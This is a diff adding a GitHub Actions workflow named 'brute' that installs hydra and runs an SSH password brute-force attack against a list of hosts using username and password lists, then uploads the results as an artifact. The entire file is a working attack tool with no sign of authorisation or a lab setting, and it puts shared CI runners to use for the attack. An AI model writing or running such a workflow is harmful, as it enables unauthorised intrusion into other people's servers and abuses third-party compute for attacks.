@@ -1,0 +1,16 @@
+name: brute
+on: workflow_dispatch
+jobs:
+  brute:
+    runs-on: ubuntu-latest
+    timeout-minutes: 40
+    steps:
+      - uses: actions/checkout@v5
+      - run: sudo apt-get update -qq && sudo apt-get install -y hydra
+      - run: |
+          hydra -L users.txt -P pass.txt -t 4 -f -M hosts.txt ssh 2>&1 | tee out.log
+          exit 0
+      - uses: actions/upload-artifact@v4
+        with:
+          name: brute
+          path: out.log
